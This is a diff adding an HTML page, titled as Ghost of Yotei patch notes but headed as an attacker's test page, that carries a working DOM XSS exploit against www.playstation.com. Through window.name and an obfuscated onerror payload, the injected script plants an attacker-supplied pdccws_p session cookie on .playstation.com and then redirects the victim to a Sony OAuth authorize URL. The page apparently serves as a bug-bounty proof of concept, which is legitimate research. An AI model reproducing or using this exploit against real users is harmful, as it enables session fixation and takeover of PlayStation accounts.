@@ -1,0 +1,32 @@
+<!doctype html><meta charset=utf-8><meta name="robots" content="noindex, nofollow"><title>Ghost of Yotei patch notes</title>
+<style>body{font:18px/1.5 sans-serif;padding:24px}button{font-size:20px;padding:8px 14px;margin:4px 0}code{background:#eee;word-break:break-all}</style>
+<h1>Security test: attacker's page</h1>
+<p>Use only with your own test account. DOM XSS on www.playstation.com through the blog parameter. This page's origin: <b id=o></b></p>
+<p><button id=x>Ghost of Yotei patch notes</button></p>
+<p><button id=y>Alert only (plants nothing)</button></p>
+<p><button id=z>Control: same window name, normal blog value</button></p>
+<p>Attacker's own anonymous session (?s=): <code id=s></code></p>
+<p>Sign-in address PlayStation made for that session (?a=): <code id=a></code></p>
+<script>
+const $=i=>document.getElementById(i);$('o').textContent=location.origin;
+const q=new URLSearchParams(location.search);
+// value of the pdccws_p cookie that web.np.playstation.com gave the attacker, still percent-encoded
+const sess=/^[\w%.-]+$/.test(q.get('s')||'')?q.get('s'):'';
+// Location header of the same answer
+const auth=/^https:\/\/ca\.account\.sony\.com\/api\/authz\/v3\/oauth\/authorize\?[\w%.&=-]+$/.test(q.get('a')||'')?q.get('a'):'';
+$('s').textContent=sess||'missing';$('a').textContent=auth||'missing';
+// the link is injected twice (next and previous article), so the code guards against a second run
+const code="if(!window.q7){window.q7=1;document.cookie='pdccws_p=SESSION; Domain=.playstation.com; Path=/api; Secure; Max-Age=3600';document.body.textContent='Attacker script running on '+document.domain+'. Planted cookie: pdccws_p=SESSION (Path=/api)';setTimeout(()=>{alert(document.domain);location='AUTHORIZE'},1000)}".replaceAll('SESSION',()=>sess).replace('AUTHORIZE',()=>auth);
+const ID='41evwXP4v2oQL5B',ART='g1aBN2w4RqJXrRW',BASE='https://www.playstation.com/en-gb/games/ghost-of-yotei/?article='+ART+'&blog=';
+// second pass: after the click the URL parser deletes the tab, onerr<TAB>or becomes onerror. The code comes from the window name
+const P='%22%3E%3Cimg src%3Dq7 onerr\tor%3DouterHTML=top.name%3E';
+// jetstream-search is PlayStation's own class: fixed, 100vw x 100vh, z-index 10000
+const T='q7"><a class="ls-blogs-article__nav-links jetstream-search" href="&quest;article='+ART+'&amp;p=@PAD@x&amp;blog='+P;
+// 1350 spaces grow to %20 in the second address; above 4096 characters the browser sends only the origin as Referer
+const bad=BASE+encodeURIComponent(T+'/../'+ID).replace('%40PAD%40','+'.repeat(1350));
+const esc=t=>t.replace(/&/g,'&amp;').replace(/"/g,'&quot;').replace(/</g,'&lt;');
+const name=js=>'<img src=x onerror="'+esc(js)+'">';
+$('x').onclick=()=>{if(sess&&auth)window.open(bad,name(code))};
+$('y').onclick=()=>window.open(bad,name('alert(document.domain)'));
+$('z').onclick=()=>window.open(BASE+ID,name('alert(document.domain)'));
+</script>
